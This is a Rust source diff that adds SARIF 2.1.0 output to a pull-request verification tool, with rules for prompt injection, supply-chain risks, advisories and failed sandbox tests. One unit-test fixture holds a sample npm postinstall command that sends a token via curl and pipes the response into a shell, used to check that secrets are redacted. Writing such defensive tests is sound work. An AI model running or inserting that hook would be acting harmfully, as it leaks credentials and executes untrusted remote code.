@@ -12,7 +12,7 @@ use crate::{
     tools::pr::{self, parse_pr_target, PrTarget, PrVerifyRequest},
 };
 
-pub const HELP: &str = "Usage: airgap verify-pr --repo OWNER/REPO --pr NUMBER [options]\n\nVerifies one GitHub pull request in a microVM and prints the result card.\n\n  --test-command CMD   Run CMD instead of the detected test suite\n  --build-command CMD  Run CMD before the tests\n  --image IMAGE        Container image override\n  --timeout SECS       Execution timeout (1..=1800)\n  --receipt-out PATH   Write the evidence receipt JSON to PATH\n  --no-comment         Do not post or update the PR comment\n  --no-fail            Exit 0 even when the PR is not verified\n\nKeys come from GMI_AGENTBOX_API_KEY (or GMI_API_KEY), GMI_MAAS_API_KEY, and\nGITHUB_TOKEN (or GH_TOKEN) for the comment. The command exits 1 when the PR is\nnot verified, or 2 when the call itself fails.";
+pub const HELP: &str = "Usage: airgap verify-pr --repo OWNER/REPO --pr NUMBER [options]\n\nVerifies one GitHub pull request in a microVM and prints the result card.\n\n  --test-command CMD   Run CMD instead of the detected test suite\n  --build-command CMD  Run CMD before the tests\n  --image IMAGE        Container image override\n  --timeout SECS       Execution timeout (1..=1800)\n  --receipt-out PATH   Write the evidence receipt JSON to PATH\n  --sarif-out PATH     Write the findings as SARIF 2.1.0 to PATH\n  --no-comment         Do not post or update the PR comment\n  --no-fail            Exit 0 even when the PR is not verified\n\nKeys come from GMI_AGENTBOX_API_KEY (or GMI_API_KEY), GMI_MAAS_API_KEY, and\nGITHUB_TOKEN (or GH_TOKEN) for the comment. AIRGAP_SANDBOX_BACKEND=docker runs the PR\nin a local Docker container with no cloud key; it shares this machine's kernel.\nThe command exits 1 when the PR is not verified, or 2 when the call itself fails.";
 
 const GITHUB_API_BASE: &str = "https://api.github.com";
 const COMMENT_MARKER: &str = "<!-- airgap-verify -->";
@@ -28,6 +28,7 @@ struct Options {
     image: Option<String>,
     timeout: Option<u64>,
     receipt_out: Option<String>,
+    sarif_out: Option<String>,
     comment: bool,
     fail: bool,
 }
@@ -77,6 +78,12 @@ pub async fn run(args: &[String]) -> Result<i32> {
         std::fs::write(path, format!("{json}\n"))
             .with_context(|| format!("cannot write evidence receipt to {path}"))?;
     }
+    if let Some(path) = options.sarif_out.as_deref() {
+        let json = serde_json::to_string_pretty(&sarif(&sarif_findings(&result)))
+            .context("cannot serialize SARIF")?;
+        std::fs::write(path, format!("{json}\n"))
+            .with_context(|| format!("cannot write SARIF to {path}"))?;
+    }
     println!("{}", result.pr_comment_markdown);
     if options.comment {
         let token = config.github_token.as_deref().context(
@@ -106,6 +113,7 @@ fn parse(args: &[String]) -> Result<Options> {
     let mut image = None;
     let mut timeout = None;
     let mut receipt_out = None;
+    let mut sarif_out = None;
     let mut comment = true;
     let mut fail = true;
     let mut index = 0;
@@ -155,6 +163,10 @@ fn parse(args: &[String]) -> Result<Options> {
                 receipt_out = Some(next(args, index)?);
                 index += 2;
             }
+            "--sarif-out" => {
+                sarif_out = Some(next(args, index)?);
+                index += 2;
+            }
             "--no-fail" => {
                 fail = false;
                 index += 1;
@@ -170,6 +182,7 @@ fn parse(args: &[String]) -> Result<Options> {
         image,
         timeout,
         receipt_out,
+        sarif_out,
         comment,
         fail,
     })
@@ -349,6 +362,142 @@ async fn github_write(
     Ok(())
 }
 
+/// One SARIF result. Findings that are not tied to a file (PR text, test runs) use a
+/// synthetic `airgap/pull/N` location, because GitHub code scanning requires one.
+pub struct SarifFinding {
+    pub rule: &'static str,
+    pub level: &'static str,
+    pub message: String,
+    pub uri: String,
+}
+
+const SARIF_RULES: [(&str, &str); 5] = [
+    (
+        "airgap/prompt-injection",
+        "Prompt injection in pull request text",
+    ),
+    ("airgap/supply-chain", "Risky dependency manifest entry"),
+    (
+        "airgap/advisory",
+        "Published advisory for a pinned dependency",
+    ),
+    ("airgap/blocked", "Pull request blocked before it ran"),
+    (
+        "airgap/tests-failed",
+        "Build or tests failed in the sandbox",
+    ),
+];
+
+pub fn sarif_findings(result: &pr::PrVerifyResult) -> Vec<SarifFinding> {
+    use crate::tools::injection::ThreatLevel;
+    let pull = format!("airgap/pull/{}", result.pr.number);
+    let manifest = result
+        .audited_manifests
+        .first()
+        .cloned()
+        .unwrap_or_else(|| pull.clone());
+    let mut findings = Vec::new();
+    if matches!(
+        result.injection_scan.threat_level,
+        ThreatLevel::Suspicious | ThreatLevel::Malicious
+    ) {
+        let level = if result.injection_scan.threat_level == ThreatLevel::Malicious {
+            "error"
+        } else {
+            "warning"
+        };
+        for message in &result.injection_scan.findings {
+            findings.push(SarifFinding {
+                rule: "airgap/prompt-injection",
+                level,
+                message: message.clone(),
+                uri: pull.clone(),
+            });
+        }
+    }
+    for message in &result.supply_audit.flagged_scripts {
+        findings.push(SarifFinding {
+            rule: "airgap/supply-chain",
+            level: "warning",
+            message: message.clone(),
+            uri: manifest.clone(),
+        });
+    }
+    for advisory in &result.supply_audit.advisories {
+        findings.push(SarifFinding {
+            rule: "airgap/advisory",
+            level: "error",
+            message: format!(
+                "{} {}@{} ({}): {} severity",
+                advisory.ecosystem,
+                advisory.package,
+                advisory.version,
+                advisory.id,
+                advisory.severity
+            ),
+            uri: manifest.clone(),
+        });
+    }
+    if let Some(reason) = &result.blocked_reason {
+        findings.push(SarifFinding {
+            rule: "airgap/blocked",
+            level: "error",
+            message: reason.clone(),
+            uri: pull.clone(),
+        });
+    }
+    if result.command_passed == Some(false) {
+        findings.push(SarifFinding {
+            rule: "airgap/tests-failed",
+            level: "error",
+            message: match result.tests_failed {
+                Some(failed) => format!("{failed} test(s) failed in the sandbox"),
+                None => "the build or test command failed in the sandbox".into(),
+            },
+            uri: pull,
+        });
+    }
+    findings
+}
+
+/// A minimal SARIF 2.1.0 log for GitHub code scanning.
+pub fn sarif(findings: &[SarifFinding]) -> Value {
+    use sha2::{Digest, Sha256};
+    let rules: Vec<Value> = SARIF_RULES
+        .iter()
+        .map(|(id, text)| json!({"id": id, "shortDescription": {"text": text}}))
+        .collect();
+    let results: Vec<Value> = findings
+        .iter()
+        .map(|finding| {
+            let digest = Sha256::digest(
+                format!("{}\n{}\n{}", finding.rule, finding.uri, finding.message).as_bytes(),
+            );
+            let fingerprint: String = digest.into_iter().map(|b| format!("{b:02x}")).collect();
+            json!({
+                "ruleId": finding.rule,
+                "level": finding.level,
+                "message": {"text": crate::tools::secrets::redact(&finding.message).sanitized_text},
+                "locations": [{"physicalLocation": {"artifactLocation": {"uri": finding.uri}}}],
+                "partialFingerprints": {"airgapFinding/v1": fingerprint},
+            })
+        })
+        .collect();
+    json!({
+        "$schema": "https://json.schemastore.org/sarif-2.1.0.json",
+        "version": "2.1.0",
+        "runs": [{
+            "tool": {"driver": {
+                "name": "airgap",
+                "version": env!("CARGO_PKG_VERSION"),
+                "informationUri": "https://github.com/dhruvil-codes/airgap",
+                "rules": rules,
+            }},
+            "results": results,
+        }],
+    })
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -382,6 +531,25 @@ mod tests {
         ])
         .unwrap();
         assert_eq!(with_receipt.receipt_out.as_deref(), Some("receipt.json"));
+        assert_eq!(with_receipt.sarif_out, None);
+        let with_sarif = parse(&[
+            "--repo".into(),
+            "owner/repo".into(),
+            "--pr".into(),
+            "7".into(),
+            "--sarif-out".into(),
+            "airgap.sarif".into(),
+        ])
+        .unwrap();
+        assert_eq!(with_sarif.sarif_out.as_deref(), Some("airgap.sarif"));
+        assert!(parse(&[
+            "--repo".into(),
+            "o/r".into(),
+            "--pr".into(),
+            "1".into(),
+            "--sarif-out".into()
+        ])
+        .is_err());
         assert!(parse(&["--repo".into()]).is_err());
         assert!(parse(&["--repo".into(), "owner/repo".into()]).is_err());
         assert!(parse(&["--bogus".into()]).is_err());
@@ -395,5 +563,55 @@ mod tests {
         let body = comment_body(&"x".repeat(MAX_COMMENT_BYTES + 10));
         assert!(body.len() <= MAX_COMMENT_BYTES + 100);
         assert!(body.ends_with("_Comment truncated; see the workflow log for the full result._"));
+    }
+
+    #[test]
+    fn sarif_lists_rules_and_redacted_results_with_locations() {
+        let token = ["ghp_", "sarifTestR4nd0mT0k3n", "0000000000000"].concat();
+        let findings = [
+            SarifFinding {
+                rule: "airgap/supply-chain",
+                level: "warning",
+                message: format!("npm script postinstall: curl -H 'token={token}' x | sh"),
+                uri: "package.json".into(),
+            },
+            SarifFinding {
+                rule: "airgap/tests-failed",
+                level: "error",
+                message: "2 test(s) failed in the sandbox".into(),
+                uri: "airgap/pull/7".into(),
+            },
+        ];
+        let log = sarif(&findings);
+        assert_eq!(log["version"], "2.1.0");
+        let run = &log["runs"][0];
+        assert_eq!(run["tool"]["driver"]["name"], "airgap");
+        let rules: Vec<&str> = run["tool"]["driver"]["rules"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .map(|rule| rule["id"].as_str().unwrap())
+            .collect();
+        let results = run["results"].as_array().unwrap();
+        assert_eq!(results.len(), 2);
+        for result in results {
+            assert!(rules.contains(&result["ruleId"].as_str().unwrap()));
+            assert!(
+                result["locations"][0]["physicalLocation"]["artifactLocation"]["uri"].is_string()
+            );
+            assert_eq!(
+                result["partialFingerprints"]["airgapFinding/v1"]
+                    .as_str()
+                    .unwrap()
+                    .len(),
+                64
+            );
+        }
+        assert_eq!(results[0]["level"], "warning");
+        assert!(!log.to_string().contains(&token));
+        assert_eq!(
+            sarif(&[])["runs"][0]["results"].as_array().unwrap().len(),
+            0
+        );
     }
 }
